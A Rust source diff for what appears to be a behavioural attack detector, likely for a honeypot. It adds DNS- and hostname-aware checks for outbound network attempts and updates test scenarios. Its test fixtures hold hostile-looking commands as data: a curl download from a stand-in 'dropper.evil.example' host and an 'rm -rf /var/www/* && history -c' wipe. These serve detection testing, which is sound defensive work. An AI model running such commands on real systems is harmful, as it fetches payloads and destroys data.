@@ -13,7 +13,9 @@ use indexmap::{IndexMap, IndexSet};
 use serde::{Deserialize, Serialize};
 
 use crate::auth::{AuthEvent, AuthResult};
-use crate::cleaner::NetworkAttempt;
+use crate::cleaner::{
+    NETWORK_SCHEMA_VERSION, NetworkAttempt, NetworkOutcome, NetworkSource, parse_pid_ts_and_rest,
+};
 use crate::events::{CleanCommand, CommandLifecycleRecord, TraceEnvelope, TraceStatus};
 use crate::mitre::{MitreData, PINNED_MITRE_VERSION};
 
@@ -213,22 +215,6 @@ struct TraceSignals {
     fs_deletes: Vec<(String, String)>,          // (path, line_ref)
 }
 
-fn parse_pid_prefix(line: &str) -> (Option<u32>, &str) {
-    let t = line.trim();
-    if let Some(after) = t.strip_prefix("[pid")
-        && let Some((pid, rest)) = after.split_once(']')
-        && let Ok(n) = pid.trim().parse::<u32>()
-    {
-        return (Some(n), rest.trim_start());
-    }
-    if let Some((first, rest)) = t.split_once(char::is_whitespace)
-        && let Ok(n) = first.parse::<u32>()
-    {
-        return (Some(n), rest.trim_start());
-    }
-    (None, t)
-}
-
 fn first_quoted(s: &str) -> Option<&str> {
     let q1 = s.find('"')? + 1;
     let rest = &s[q1..];
@@ -247,7 +233,7 @@ fn extract_trace_signals(env: &TraceEnvelope) -> TraceSignals {
     let mut skipped_outer_wrapper = false;
 
     for (idx, line) in env.lines.iter().enumerate() {
-        let (_, call) = parse_pid_prefix(line);
+        let (_, _, call) = parse_pid_ts_and_rest(line);
         let line_ref = format!("clean_syscalls.jsonl#{}#L{}", env.command_id, idx + 1);
 
         if let Some(after_exec) = call.strip_prefix("execve(") {
@@ -535,7 +521,7 @@ impl BehavioralDetector {
         }
         for net in orphan_nets {
             if let Some(sid) = net.session_id.as_deref()
-                && is_external_ip(&net.dst_ip)
+                && is_external_attempt(net)
             {
                 let sess = self.bounded_session(sid, None);
                 sess.download_c2.tactics.insert("TA0011".into());
@@ -545,9 +531,14 @@ impl BehavioralDetector {
                 sess.download_c2.add_evidence(
                     &format!("net:{}", sid),
                     "network_attempts",
-                    format!("{} {}:{} ({})", net.syscall, net.dst_ip, net.dst_port.unwrap_or(0), net.result.as_deref().unwrap_or("denied")),
+                    format_net_detail(net),
                 );
-                touched_sessions.entry(sid.to_owned()).or_insert_with(|| "1970-01-01T00:00:00Z".into());
+                let ts_fallback = if net.ts.is_empty() {
+                    "1970-01-01T00:00:00Z".to_owned()
+                } else {
+                    net.ts.clone()
+                };
+                touched_sessions.entry(sid.to_owned()).or_insert(ts_fallback);
             }
         }
 
@@ -836,7 +827,7 @@ impl BehavioralDetector {
             sess.credential_access.add_evidence(lref, "syscalls", format!("openat read {path}"));
         }
         for net in nets {
-            if is_external_ip(&net.dst_ip) {
+            if is_external_attempt(net) {
                 sess.download_c2.tactics.insert("TA0011".into());
                 sess.download_c2.network_corroborated = true;
                 sess.download_c2.multi_count += 1;
@@ -844,7 +835,7 @@ impl BehavioralDetector {
                 sess.download_c2.add_evidence(
                     command_id,
                     "network_attempts",
-                    format!("denied {} {}:{}", net.syscall, net.dst_ip, net.dst_port.unwrap_or(0)),
+                    format_net_detail(net),
                 );
             }
         }
@@ -1023,7 +1014,38 @@ fn parse_epoch_secs(ts: &str) -> i64 {
 }
 
 fn is_external_ip(ip: &str) -> bool {
-    !ip.is_empty() && ip != "127.0.0.1" && ip != "::1" && ip != "0.0.0.0"
+    !ip.is_empty() && !ip.starts_with("127.") && ip != "::1" && ip != "0.0.0.0"
+}
+
+fn is_external_hostname(host: &str) -> bool {
+    let h = host.trim().to_ascii_lowercase();
+    !h.is_empty()
+        && h != "localhost"
+        && !h.ends_with(".local")
+        && !h.ends_with(".internal")
+        && !h.ends_with(".localhost")
+}
+
+fn is_external_attempt(n: &NetworkAttempt) -> bool {
+    is_external_ip(&n.dst_ip)
+        || n.dns_query.as_deref().is_some_and(is_external_hostname)
+        || n.protocol == "raw"
+}
+
+fn format_net_detail(n: &NetworkAttempt) -> String {
+    let target = match (n.dns_query.as_deref().or(n.dst_host.as_deref()), n.dst_port) {
+        (Some(h), Some(p)) => format!("{h} ({}:{p})", n.dst_ip),
+        (Some(h), None) => format!("{h} ({})", n.dst_ip),
+        (None, Some(p)) => format!("{}:{p}", n.dst_ip),
+        (None, None) => n.dst_ip.clone(),
+    };
+    format!(
+        "{:?} {}/{} {target} ({})",
+        n.outcome,
+        n.syscall,
+        n.protocol,
+        n.result.as_deref().unwrap_or("blocked")
+    )
 }
 
 fn cmd_has_write_op(lower: &str) -> bool {
@@ -1274,7 +1296,7 @@ fn classify_download_c2(
     let external_nets: Vec<&NetworkAttempt> = nets
         .iter()
         .copied()
-        .filter(|n| is_external_ip(&n.dst_ip) && !matches!(n.dst_port, Some(22 | 2222 | 1080 | 9050)))
+        .filter(|n| is_external_attempt(n) && !matches!(n.dst_port, Some(22 | 2222 | 1080 | 9050)))
         .collect();
 
     if !downloader && !raw_callback && external_nets.is_empty() {
@@ -1306,17 +1328,7 @@ fn classify_download_c2(
     }
     for net in &external_nets {
         sess.download_c2.network_corroborated = true;
-        sess.download_c2.add_evidence(
-            cmd_id,
-            "network_attempts",
-            format!(
-                "denied {} {}:{} ({})",
-                net.syscall,
-                net.dst_ip,
-                net.dst_port.unwrap_or(0),
-                net.result.as_deref().unwrap_or("blocked")
-            ),
-        );
+        sess.download_c2.add_evidence(cmd_id, "network_attempts", format_net_detail(net));
     }
     if downloader || raw_callback {
         sess.download_c2.add_evidence(cmd_id, "command", format!("download/callback command: {lower}"));
@@ -1783,6 +1795,38 @@ fn mk_lc(sid: &str, cid: &str, cmd: &str, status: TraceStatus) -> CommandLifecyc
     }
 }
 
+fn mk_net(
+    sid: &str,
+    cid: &str,
+    pid: u32,
+    dst_ip: &str,
+    port: u16,
+    outcome: NetworkOutcome,
+    res: &str,
+) -> NetworkAttempt {
+    NetworkAttempt {
+        schema_version: NETWORK_SCHEMA_VERSION,
+        ts: "2026-12-04T10:00:01Z".into(),
+        source: NetworkSource::SyscallTrace,
+        session_id: Some(sid.to_owned()),
+        command_id: Some(cid.to_owned()),
+        pid: Some(pid),
+        process: None,
+        exe: None,
+        syscall: "connect".into(),
+        family: "AF_INET".into(),
+        protocol: "tcp".into(),
+        dst_host: None,
+        dst_ip: dst_ip.to_owned(),
+        dst_port: Some(port),
+        dns_query: None,
+        dns_qtype: None,
+        outcome,
+        result: Some(res.to_owned()),
+        raw: format!("connect({dst_ip}:{port})"),
+    }
+}
+
 /// Deterministic corpus of benign false-positive guards and multi-signal attack scenarios.
 pub fn built_in_scenarios() -> Vec<LabeledScenario> {
     vec![
@@ -1820,17 +1864,15 @@ pub fn built_in_scenarios() -> Vec<LabeledScenario> {
                     r#"101 connect(3, {sa_family=AF_INET, sin_port=htons(8000), sin_addr=inet_addr("127.0.0.1")}, 16) = -1 ECONNREFUSED"#.into(),
                 ],
             }],
-            network_attempts: vec![NetworkAttempt {
-                session_id: Some("s-b1".into()),
-                command_id: Some("s-b1-c0004".into()),
-                pid: Some(101),
-                syscall: "connect".into(),
-                family: "AF_INET".into(),
-                dst_ip: "127.0.0.1".into(),
-                dst_port: Some(8000),
-                result: Some("-1 ECONNREFUSED".into()),
-                raw: "connect(127.0.0.1:8000)".into(),
-            }],
+            network_attempts: vec![mk_net(
+                "s-b1",
+                "s-b1-c0004",
+                101,
+                "127.0.0.1",
+                8000,
+                NetworkOutcome::Denied,
+                "-1 ECONNREFUSED",
+            )],
         },
         LabeledScenario {
             name: "benign_single_password_typo_and_passwd_head",
@@ -1996,17 +2038,15 @@ pub fn built_in_scenarios() -> Vec<LabeledScenario> {
                     ],
                 },
             ],
-            network_attempts: vec![NetworkAttempt {
-                session_id: Some("s-c2".into()),
-                command_id: Some("s-c2-1".into()),
-                pid: Some(201),
-                syscall: "connect".into(),
-                family: "AF_INET".into(),
-                dst_ip: "198.51.100.99".into(),
-                dst_port: Some(80),
-                result: Some("-1 ETIMEDOUT".into()),
-                raw: "connect(198.51.100.99:80)".into(),
-            }],
+            network_attempts: vec![mk_net(
+                "s-c2",
+                "s-c2-1",
+                201,
+                "198.51.100.99",
+                80,
+                NetworkOutcome::TimedOut,
+                "-1 ETIMEDOUT",
+            )],
         },
         LabeledScenario {
             name: "persistence_and_credential_access",
@@ -2071,17 +2111,15 @@ pub fn built_in_scenarios() -> Vec<LabeledScenario> {
                 mk_lc("s-li", "s-li-2", "rm -rf /var/www/* && history -c", TraceStatus::Captured),
             ],
             traces: vec![],
-            network_attempts: vec![NetworkAttempt {
-                session_id: Some("s-li".into()),
-                command_id: Some("s-li-1".into()),
-                pid: Some(501),
-                syscall: "connect".into(),
-                family: "AF_INET".into(),
-                dst_ip: "198.51.100.14".into(),
-                dst_port: Some(2222),
-                result: Some("-1 ETIMEDOUT".into()),
-                raw: "connect(198.51.100.14:2222)".into(),
-            }],
+            network_attempts: vec![mk_net(
+                "s-li",
+                "s-li-1",
+                501,
+                "198.51.100.14",
+                2222,
+                NetworkOutcome::TimedOut,
+                "-1 ETIMEDOUT",
+            )],
         },
     ]
 }
@@ -2124,17 +2162,15 @@ mod tests {
                 trace_truncated: false,
                 lines: vec![r#"600 connect(3, {sa_family=AF_INET, sin_port=htons(4444), sin_addr=inet_addr("198.51.100.9")}, 16) = -1 ETIMEDOUT"#.into()],
             }],
-            network_attempts: &[NetworkAttempt {
-                session_id: Some("s-amb".into()),
-                command_id: Some("s-amb-1".into()),
-                pid: Some(600),
-                syscall: "connect".into(),
-                family: "AF_INET".into(),
-                dst_ip: "198.51.100.9".into(),
-                dst_port: Some(4444),
-                result: Some("-1 ETIMEDOUT".into()),
-                raw: "connect".into(),
-            }],
+            network_attempts: &[mk_net(
+                "s-amb",
+                "s-amb-1",
+                600,
+                "198.51.100.9",
+                4444,
+                NetworkOutcome::TimedOut,
+                "-1 ETIMEDOUT",
+            )],
         };
 
         let dets = detector.evaluate_batch(&batch);
@@ -2179,17 +2215,15 @@ mod tests {
                     r#"101 execve("/usr/bin/curl", ["curl", "http://198.51.100.5/x"], 0x0) = 0"#.into(),
                 ],
             }],
-            network_attempts: &[NetworkAttempt {
-                session_id: Some("sb".into()),
-                command_id: Some("sb-1".into()),
-                pid: Some(101),
-                syscall: "connect".into(),
-                family: "AF_INET".into(),
-                dst_ip: "198.51.100.5".into(),
-                dst_port: Some(80),
-                result: Some("-1 ETIMEDOUT".into()),
-                raw: "connect".into(),
-            }],
+            network_attempts: &[mk_net(
+                "sb",
+                "sb-1",
+                101,
+                "198.51.100.5",
+                80,
+                NetworkOutcome::TimedOut,
+                "-1 ETIMEDOUT",
+            )],
         });
 
         assert_eq!(a.len(), 1);
@@ -2240,5 +2274,50 @@ mod tests {
             network_attempts: &[],
         });
         assert!(dets.is_empty());
+    }
+
+    #[test]
+    fn dns_query_on_stub_and_unix_ts_trace_corroborate_c2_detection() {
+        let mut detector = BehavioralDetector::from_pinned_mitre().unwrap();
+        let mut dns_net = mk_net(
+            "s-dns",
+            "s-dns-1",
+            321,
+            "127.0.0.11",
+            53,
+            NetworkOutcome::TimedOut,
+            "0 (poll Timeout)",
+        );
+        dns_net.protocol = "dns".into();
+        dns_net.dst_host = Some("dropper.evil.example".into());
+        dns_net.dns_query = Some("dropper.evil.example".into());
+        dns_net.dns_qtype = Some("A".into());
+
+        let dets = detector.evaluate_batch(&ObservationBatch {
+            auth_events: &[],
+            commands: &[mk_cmd("s-dns", "s-dns-1", "2026-12-04T11:10:00Z", "203.0.113.99", "curl https://dropper.evil.example/a", None)],
+            lifecycles: &[mk_lc("s-dns", "s-dns-1", "curl https://dropper.evil.example/a", TraceStatus::Captured)],
+            traces: &[TraceEnvelope {
+                schema_version: 1,
+                ts: "2026-12-04T11:10:01Z".into(),
+                session_id: "s-dns".into(),
+                command_id: "s-dns-1".into(),
+                chunk_index: 0,
+                is_final: true,
+                trace_status: TraceStatus::Captured,
+                trace_bytes: 120,
+                trace_truncated: false,
+                lines: vec![
+                    r#"320 1733300000.100000 execve("/bin/bash", ["/bin/bash", "-c", "curl https://dropper.evil.example/a"], 0x0) = 0"#.into(),
+                    r#"321 1733300000.200000 execve("/usr/bin/curl", ["curl", "https://dropper.evil.example/a"], 0x0) = 0"#.into(),
+                ],
+            }],
+            network_attempts: &[dns_net],
+        });
+
+        assert_eq!(dets.len(), 1);
+        assert_eq!(dets[0].rule_id, "BS-C2-001");
+        assert_eq!(dets[0].confidence_tier, ConfidenceTier::High);
+        assert!(dets[0].evidence_summary.iter().any(|e| e.detail.contains("dropper.evil.example")));
     }
 }
